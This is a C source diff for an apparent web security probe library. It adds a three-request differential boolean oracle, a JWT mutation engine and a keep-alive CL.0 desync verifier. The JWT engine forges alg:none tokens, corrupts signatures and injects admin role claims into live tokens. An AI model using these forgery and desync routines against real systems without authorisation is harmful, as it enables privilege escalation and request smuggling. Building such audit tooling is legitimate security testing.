@@ -4640,3 +4640,525 @@ int rico_probe_h2_grpc_exchange(
     close(sock);
     return RICO_PROBE_OK;
 }
+
+/* ============================================================================
+ * 3-PHASE DIFFERENTIAL HTTP BOOLEAN/RESPONSE ORACLE ENGINE (A/B/C COMPARISON)
+ * ============================================================================ */
+
+static void rico_extract_http_body_metrics(
+    const rico_probe_http_response_t *resp,
+    size_t *body_len_out,
+    uint64_t *body_hash_out,
+    bool *is_echo_out)
+{
+    const char *bsep = strstr(resp->resp_buf, "\r\n\r\n");
+    const char *body = bsep ? (bsep + 4) : "";
+    size_t blen = (bsep && resp->resp_len >= (size_t)(body - resp->resp_buf))
+                      ? (resp->resp_len - (size_t)(body - resp->resp_buf))
+                      : 0;
+    if (body_len_out) *body_len_out = blen;
+    if (body_hash_out) *body_hash_out = rico_fnv1a64(body, blen);
+    if (is_echo_out) {
+        *is_echo_out = (body[0] != '\0' &&
+                        strstr(body, "Hostname:") != NULL &&
+                        strstr(body, "RemoteAddr:") != NULL &&
+                        (strstr(body, "HTTP/1.") != NULL || strstr(body, "Host:") != NULL));
+    }
+}
+
+int rico_probe_differential_http_audit(
+    const char *target_host,
+    int target_port,
+    const char *base_req,
+    size_t base_len,
+    const char *true_req,
+    size_t true_len,
+    const char *false_req,
+    size_t false_len,
+    uint32_t timeout_sec,
+    rico_probe_diff_result_t *out_res)
+{
+    if (!base_req || base_len == 0 || !true_req || true_len == 0 ||
+        !false_req || false_len == 0 || !out_res) {
+        return RICO_PROBE_ERR_INVALID;
+    }
+    memset(out_res, 0, sizeof(*out_res));
+    snprintf(out_res->verdict, sizeof(out_res->verdict), "TARGET_UNREACHABLE");
+    if (timeout_sec == 0) timeout_sec = 4U;
+
+    rico_probe_http_response_t resp;
+    bool is_echo = false;
+
+    /* Phase 1: Baseline Request */
+    memset(&resp, 0, sizeof(resp));
+    int rc_base = rico_probe_http_exchange_len(target_host, target_port, base_req, base_len, timeout_sec, &resp);
+    if (rc_base != RICO_PROBE_OK || !resp.connection_success) {
+        if (!resp.connection_success) return RICO_PROBE_ERR_FAILED;
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+        return RICO_PROBE_OK;
+    }
+    out_res->base_status = resp.http_status;
+    rico_extract_http_body_metrics(&resp, &out_res->base_body_len, &out_res->base_hash, &is_echo);
+    rico_secure_wipe_internal(&resp, sizeof(resp));
+
+    if (out_res->base_status <= 0) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->base_status == 404) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "ENDPOINT_NOT_FOUND_404");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->base_status == 429) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "RATE_LIMITED_429");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->base_status == 422) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "INVALID_ID_FORMAT_REJECTED_422");
+        return RICO_PROBE_OK;
+    }
+
+    /* Phase 2: Logical TRUE Mutation Request */
+    memset(&resp, 0, sizeof(resp));
+    int rc_true = rico_probe_http_exchange_len(target_host, target_port, true_req, true_len, timeout_sec, &resp);
+    if (rc_true != RICO_PROBE_OK || resp.timeout_or_reset || resp.http_status <= 0) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+        return RICO_PROBE_OK;
+    }
+    out_res->true_status = resp.http_status;
+    bool true_echo = false;
+    rico_extract_http_body_metrics(&resp, &out_res->true_body_len, &out_res->true_hash, &true_echo);
+    rico_secure_wipe_internal(&resp, sizeof(resp));
+
+    if (out_res->true_status == 404) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "ENDPOINT_NOT_FOUND_404");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->true_status == 429) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "RATE_LIMITED_429");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->true_status == 422) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "INVALID_ID_FORMAT_REJECTED_422");
+        return RICO_PROBE_OK;
+    }
+    if (out_res->true_status == 400 || out_res->true_status == 401 ||
+        out_res->true_status == 403 || out_res->true_status == 405 || out_res->true_status == 406) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "WAF_OR_VALIDATION_BLOCKED");
+        return RICO_PROBE_OK;
+    }
+
+    /* Phase 3: Logical FALSE / Contradiction Request */
+    memset(&resp, 0, sizeof(resp));
+    int rc_false = rico_probe_http_exchange_len(target_host, target_port, false_req, false_len, timeout_sec, &resp);
+    if (rc_false != RICO_PROBE_OK || resp.timeout_or_reset || resp.http_status <= 0) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+        return RICO_PROBE_OK;
+    }
+    out_res->false_status = resp.http_status;
+    rico_extract_http_body_metrics(&resp, &out_res->false_body_len, &out_res->false_hash, NULL);
+    rico_secure_wipe_internal(&resp, sizeof(resp));
+
+    if (out_res->false_status == 429) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "RATE_LIMITED_429");
+        return RICO_PROBE_OK;
+    }
+    if (is_echo || true_echo) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DIAGNOSTIC_ECHO_BACKEND_NO_ORACLE");
+        return RICO_PROBE_OK;
+    }
+
+    size_t diff_bt = (out_res->true_body_len >= out_res->base_body_len)
+                         ? (out_res->true_body_len - out_res->base_body_len)
+                         : (out_res->base_body_len - out_res->true_body_len);
+    size_t diff_tf = (out_res->true_body_len >= out_res->false_body_len)
+                         ? (out_res->true_body_len - out_res->false_body_len)
+                         : (out_res->false_body_len - out_res->true_body_len);
+
+    out_res->true_matches_base = (out_res->true_status == out_res->base_status) &&
+                                 (out_res->true_hash == out_res->base_hash ||
+                                  (out_res->base_body_len > 0 && diff_bt <= 8U));
+    out_res->false_diverges = (out_res->false_status != out_res->true_status) ||
+                              (out_res->false_hash != out_res->true_hash && diff_tf > 8U);
+
+    if (out_res->base_status >= 200 && out_res->base_status < 300 &&
+        out_res->true_matches_base && out_res->false_diverges) {
+        out_res->differential_confirmed = true;
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DIFFERENTIAL_BOOLEAN_ORACLE_CONFIRMED");
+    } else if (out_res->true_status >= 500 || out_res->false_status >= 500) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "BACKEND_5XX_DIFFERENTIAL_ERROR");
+    } else {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "NO_DIFFERENTIAL_BEHAVIOR_SAFE");
+    }
+    return RICO_PROBE_OK;
+}
+
+/* ============================================================================
+ * LIVE JWT BASE64URL DECODER & DYNAMIC CRYPTOGRAPHIC TOKEN MUTATION ENGINE
+ * ============================================================================ */
+
+static size_t rico_base64url_encode(const uint8_t *in, size_t in_len, char *out, size_t out_cap) {
+    static const char k_b64u[] = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789-_";
+    if (!in || !out || out_cap == 0) return 0;
+    size_t pos = 0;
+    for (size_t i = 0; i < in_len; i += 3U) {
+        if (pos + 5U > out_cap) break;
+        uint32_t v = ((uint32_t)in[i]) << 16;
+        if (i + 1U < in_len) v |= ((uint32_t)in[i + 1U]) << 8;
+        if (i + 2U < in_len) v |= (uint32_t)in[i + 2U];
+        out[pos++] = k_b64u[(v >> 18) & 0x3fU];
+        out[pos++] = k_b64u[(v >> 12) & 0x3fU];
+        if (i + 1U < in_len) out[pos++] = k_b64u[(v >> 6) & 0x3fU];
+        if (i + 2U < in_len) out[pos++] = k_b64u[v & 0x3fU];
+    }
+    out[pos] = '\0';
+    return pos;
+}
+
+static int rico_b64u_val(char c) {
+    if (c >= 'A' && c <= 'Z') return c - 'A';
+    if (c >= 'a' && c <= 'z') return c - 'a' + 26;
+    if (c >= '0' && c <= '9') return c - '0' + 52;
+    if (c == '-' || c == '+') return 62;
+    if (c == '_' || c == '/') return 63;
+    return -1;
+}
+
+static size_t rico_base64url_decode(const char *in, size_t in_len, uint8_t *out, size_t out_cap) {
+    if (!in || !out || out_cap == 0) return 0;
+    size_t pos = 0;
+    uint32_t acc = 0;
+    int bits = 0;
+    for (size_t i = 0; i < in_len; i++) {
+        if (in[i] == '=') break;
+        int v = rico_b64u_val(in[i]);
+        if (v < 0) return 0;
+        acc = (acc << 6) | (uint32_t)v;
+        bits += 6;
+        if (bits >= 8) {
+            bits -= 8;
+            if (pos + 1U >= out_cap) break;
+            out[pos++] = (uint8_t)((acc >> bits) & 0xffU);
+        }
+    }
+    out[pos] = '\0';
+    return pos;
+}
+
+int rico_probe_mutate_live_jwt(
+    const char *params_json,
+    rico_jwt_mutation_mode_t mode,
+    char *out_jwt,
+    size_t out_cap,
+    bool *used_live_token_out)
+{
+    if (used_live_token_out) *used_live_token_out = false;
+    if (!out_jwt || out_cap < 128U) return RICO_PROBE_ERR_INVALID;
+    out_jwt[0] = '\0';
+
+    static const char k_default_jwt[] =
+        "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9."
+        "eyJzdWIiOiJ1c2VyLTEwMSIsInJvbGUiOiJ1c2VyIn0."
+        "SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c";
+
+    char raw_tok[1536] = {0};
+    bool is_live = false;
+    if (params_json && params_json[0] != '\0') {
+        if (rico_probe_param_get_str(params_json, "auth_token", raw_tok, sizeof(raw_tok), "") == RICO_PROBE_OK &&
+            raw_tok[0] != '\0') {
+            if (!rico_http_token_is_safe(raw_tok)) {
+                rico_secure_wipe_internal(raw_tok, sizeof(raw_tok));
+                return RICO_PROBE_ERR_INVALID;
+            }
+            const char *d1 = strchr(raw_tok, '.');
+            const char *d2 = d1 ? strchr(d1 + 1, '.') : NULL;
+            if (d1 && d2 && d1 > raw_tok && d2 > d1 + 1) {
+                is_live = true;
+            }
+        }
+    }
+    if (!is_live) {
+        snprintf(raw_tok, sizeof(raw_tok), "%s", k_default_jwt);
+    }
+    if (used_live_token_out) *used_live_token_out = is_live;
+
+    const char *dot1 = strchr(raw_tok, '.');
+    const char *dot2 = dot1 ? strchr(dot1 + 1, '.') : NULL;
+    if (!dot1 || !dot2) {
+        rico_secure_wipe_internal(raw_tok, sizeof(raw_tok));
+        return RICO_PROBE_ERR_INVALID;
+    }
+
+    size_t hdr_len = (size_t)(dot1 - raw_tok);
+    size_t pay_len = (size_t)(dot2 - (dot1 + 1));
+    const char *sig_ptr = dot2 + 1;
+    size_t sig_len = strlen(sig_ptr);
+
+    char hdr_b64[512] = {0};
+    char pay_b64[768] = {0};
+    char sig_b64[512] = {0};
+    if (hdr_len >= sizeof(hdr_b64) || pay_len >= sizeof(pay_b64) || sig_len >= sizeof(sig_b64)) {
+        rico_secure_wipe_internal(raw_tok, sizeof(raw_tok));
+        return RICO_PROBE_ERR_INVALID;
+    }
+    memcpy(hdr_b64, raw_tok, hdr_len);
+    memcpy(pay_b64, dot1 + 1, pay_len);
+    memcpy(sig_b64, sig_ptr, sig_len);
+    rico_secure_wipe_internal(raw_tok, sizeof(raw_tok));
+
+    int written = -1;
+    if (mode == RICO_JWT_MUTATE_SIG_CORRUPT) {
+        if (sig_len < 4U) {
+            snprintf(sig_b64, sizeof(sig_b64), "corrupted_rric00_sig");
+            sig_len = strlen(sig_b64);
+        } else {
+            for (size_t i = 0; i < 4U && i < sig_len; i++) {
+                sig_b64[i] = (sig_b64[i] == 'A') ? 'Z' : 'A';
+            }
+        }
+        written = snprintf(out_jwt, out_cap, "%s.%s.%s", hdr_b64, pay_b64, sig_b64);
+    } else if (mode == RICO_JWT_MUTATE_ALG_NONE) {
+        static const char k_alg_none_hdr[] = "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0";
+        written = snprintf(out_jwt, out_cap, "%s.%s.", k_alg_none_hdr, pay_b64);
+    } else if (mode == RICO_JWT_MUTATE_CLAIM_ADMIN) {
+        uint8_t dec_pay[512] = {0};
+        size_t dec_len = rico_base64url_decode(pay_b64, pay_len, dec_pay, sizeof(dec_pay));
+        char new_json[768] = {0};
+        if (dec_len > 2U && dec_pay[0] == '{') {
+            char *last_brace = strrchr((char *)dec_pay, '}');
+            if (last_brace && last_brace > (char *)dec_pay) {
+                *last_brace = '\0';
+                snprintf(new_json, sizeof(new_json),
+                         "%s,\"role\":\"admin\",\"is_admin\":true,\"scope\":\"admin\"}",
+                         (const char *)dec_pay);
+            }
+        }
+        if (new_json[0] == '\0') {
+            snprintf(new_json, sizeof(new_json),
+                     "{\"sub\":\"user-101\",\"role\":\"admin\",\"is_admin\":true,\"scope\":\"admin\"}");
+        }
+        char mut_pay_b64[1024] = {0};
+        rico_base64url_encode((const uint8_t *)new_json, strlen(new_json), mut_pay_b64, sizeof(mut_pay_b64));
+        written = snprintf(out_jwt, out_cap, "%s.%s.%s", hdr_b64, mut_pay_b64,
+                           sig_b64[0] ? sig_b64 : "SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c");
+        rico_secure_wipe_internal(dec_pay, sizeof(dec_pay));
+        rico_secure_wipe_internal(new_json, sizeof(new_json));
+        rico_secure_wipe_internal(mut_pay_b64, sizeof(mut_pay_b64));
+    }
+
+    rico_secure_wipe_internal(hdr_b64, sizeof(hdr_b64));
+    rico_secure_wipe_internal(pay_b64, sizeof(pay_b64));
+    rico_secure_wipe_internal(sig_b64, sizeof(sig_b64));
+    if (written <= 0 || (size_t)written >= out_cap) {
+        out_jwt[0] = '\0';
+        return RICO_PROBE_ERR_INVALID;
+    }
+    return RICO_PROBE_OK;
+}
+
+/* ============================================================================
+ * SINGLE-SOCKET HTTP KEEP-ALIVE PIPELINE / CL.0 DESYNC VERIFIER
+ * ============================================================================ */
+
+static int rico_read_one_http_response(
+    int sock,
+    void *tls_conn_ptr,
+    bool is_tls,
+    char *buf,
+    size_t cap,
+    size_t *out_total,
+    int *out_status)
+{
+    if (!buf || cap < 64U || !out_total || !out_status) return RICO_PROBE_ERR_INVALID;
+    *out_total = 0;
+    *out_status = 0;
+    buf[0] = '\0';
+
+    size_t tot = 0;
+    while (tot < cap - 1U) {
+        int r;
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        rico_openssl_conn_t *tls = (rico_openssl_conn_t *)tls_conn_ptr;
+        if (is_tls && tls && tls->ssl) {
+            r = tls->fn_read(tls->ssl, buf + tot, (int)(cap - 1U - tot));
+        } else
+#endif
+        {
+            (void)tls_conn_ptr;
+            (void)is_tls;
+            r = (int)recv(sock, buf + tot, (int)(cap - 1U - tot), 0);
+        }
+        if (r > 0) {
+            tot += (size_t)r;
+            buf[tot] = '\0';
+            if (rico_http_response_buf_complete(buf, tot)) {
+                break;
+            }
+        } else {
+            break;
+        }
+    }
+    *out_total = tot;
+    if (tot >= 12U && strncmp(buf, "HTTP/", 5) == 0) {
+        const char *sp = strchr(buf, ' ');
+        if (sp && (sp - buf) < 20) {
+            *out_status = atoi(sp + 1);
+        }
+    }
+    return (tot > 0) ? RICO_PROBE_OK : RICO_PROBE_ERR_FAILED;
+}
+
+int rico_probe_keepalive_pipeline_audit(
+    const char *target_host,
+    int target_port,
+    const char *first_req,
+    size_t first_len,
+    const char *second_req,
+    size_t second_len,
+    uint32_t timeout_sec,
+    rico_probe_pipeline_result_t *out_res)
+{
+    if (!first_req || first_len == 0 || !second_req || second_len == 0 || !out_res) {
+        return RICO_PROBE_ERR_INVALID;
+    }
+    memset(out_res, 0, sizeof(*out_res));
+    snprintf(out_res->verdict, sizeof(out_res->verdict), "TARGET_UNREACHABLE");
+    if (!target_host || target_host[0] == '\0') target_host = "127.0.0.1";
+    if (target_port <= 0 || target_port > 65535) target_port = 80;
+    if (timeout_sec == 0) timeout_sec = 3U;
+
+    ensure_winsock_initialized();
+
+    bool conn_ok = false;
+    int sock = rico_tcp_connect_socket(target_host, target_port, timeout_sec, &conn_ok, NULL, 0);
+    if (sock < 0 || !conn_ok) {
+        return RICO_PROBE_ERR_FAILED;
+    }
+
+    bool is_tls = (target_port == 443 || target_port == 8443);
+    if (s_active_probe_ctx && s_active_probe_ctx->params_json && s_active_probe_ctx->params_json[0] != '\0') {
+        is_tls = rico_probe_param_get_bool(s_active_probe_ctx->params_json, "use_tls", is_tls);
+    }
+
+    void *tls_ptr = NULL;
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+    rico_openssl_conn_t tls;
+    memset(&tls, 0, sizeof(tls));
+    if (is_tls) {
+        if (rico_openssl_open(sock, target_host, NULL, 0, &tls, NULL, 0, NULL, 0, NULL, 0) != RICO_PROBE_OK) {
+            close(sock);
+            out_res->timeout_or_reset = true;
+            snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+            return RICO_PROBE_OK;
+        }
+        tls_ptr = &tls;
+    }
+#endif
+
+    /* Send first request on persistent socket */
+    size_t sent1 = 0;
+    while (sent1 < first_len) {
+        int w;
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        w = (is_tls && tls.ssl) ? tls.fn_write(tls.ssl, first_req + sent1, (int)(first_len - sent1))
+                                 : (int)send(sock, first_req + sent1, (int)(first_len - sent1), 0);
+#else
+        w = (int)send(sock, first_req + sent1, (int)(first_len - sent1), 0);
+#endif
+        if (w <= 0) break;
+        sent1 += (size_t)w;
+    }
+
+    char rbuf1[4096];
+    if (rico_read_one_http_response(sock, tls_ptr, is_tls, rbuf1, sizeof(rbuf1),
+                                    &out_res->first_len, &out_res->first_status) != RICO_PROBE_OK ||
+        out_res->first_status <= 0) {
+        out_res->timeout_or_reset = true;
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "DEFENSE_CONNECTION_RESET");
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        if (is_tls && tls.ssl) rico_openssl_close(&tls);
+#endif
+        close(sock);
+        return RICO_PROBE_OK;
+    }
+
+    if (out_res->first_status == 404) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "ENDPOINT_NOT_FOUND_404");
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        if (is_tls && tls.ssl) rico_openssl_close(&tls);
+#endif
+        close(sock);
+        return RICO_PROBE_OK;
+    }
+    if (out_res->first_status == 429) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "RATE_LIMITED_429");
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        if (is_tls && tls.ssl) rico_openssl_close(&tls);
+#endif
+        close(sock);
+        return RICO_PROBE_OK;
+    }
+    if (out_res->first_status == 422) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "INVALID_ID_FORMAT_REJECTED_422");
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+        if (is_tls && tls.ssl) rico_openssl_close(&tls);
+#endif
+        close(sock);
+        return RICO_PROBE_OK;
+    }
+
+    /* Check if extra coalesced HTTP response already arrived in rbuf1 */
+    const char *second_http_in_first = strstr(rbuf1 + 12, "HTTP/1.");
+    if (second_http_in_first) {
+        out_res->socket_reused = true;
+        const char *sp = strchr(second_http_in_first, ' ');
+        if (sp && (sp - second_http_in_first) < 20) {
+            out_res->second_status = atoi(sp + 1);
+        }
+        out_res->second_len = strlen(second_http_in_first);
+    } else {
+        /* Send second follow-up request on the SAME socket */
+        size_t sent2 = 0;
+        while (sent2 < second_len) {
+            int w;
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+            w = (is_tls && tls.ssl) ? tls.fn_write(tls.ssl, second_req + sent2, (int)(second_len - sent2))
+                                     : (int)send(sock, second_req + sent2, (int)(second_len - sent2), 0);
+#else
+            w = (int)send(sock, second_req + sent2, (int)(second_len - sent2), 0);
+#endif
+            if (w <= 0) break;
+            sent2 += (size_t)w;
+        }
+        if (sent2 == second_len) {
+            char rbuf2[4096];
+            if (rico_read_one_http_response(sock, tls_ptr, is_tls, rbuf2, sizeof(rbuf2),
+                                            &out_res->second_len, &out_res->second_status) == RICO_PROBE_OK &&
+                out_res->second_status > 0) {
+                out_res->socket_reused = true;
+            }
+            rico_secure_wipe_internal(rbuf2, sizeof(rbuf2));
+        }
+    }
+
+    rico_secure_wipe_internal(rbuf1, sizeof(rbuf1));
+#if !defined(_WIN32) && !defined(RICO_STATIC_BUILD)
+    if (is_tls && tls.ssl) rico_openssl_close(&tls);
+#endif
+    close(sock);
+
+    if (out_res->first_status == 400 || out_res->first_status == 403 ||
+        out_res->first_status == 405 || out_res->first_status == 406) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "WAF_OR_PROXY_BLOCKED_DESYNC");
+    } else if (out_res->socket_reused &&
+               out_res->first_status >= 200 && out_res->first_status < 400 &&
+               (out_res->second_status == 404 || out_res->second_status == 400 || out_res->second_status == 405)) {
+        out_res->second_poisoned = true;
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "KEEPALIVE_CL0_DESYNC_POISONED");
+    } else if (!out_res->socket_reused) {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "CONNECTION_CLOSED_AFTER_FIRST_SAFE");
+    } else {
+        snprintf(out_res->verdict, sizeof(out_res->verdict), "KEEPALIVE_FRAMING_ISOLATED_SAFE");
+    }
+    return RICO_PROBE_OK;
+}
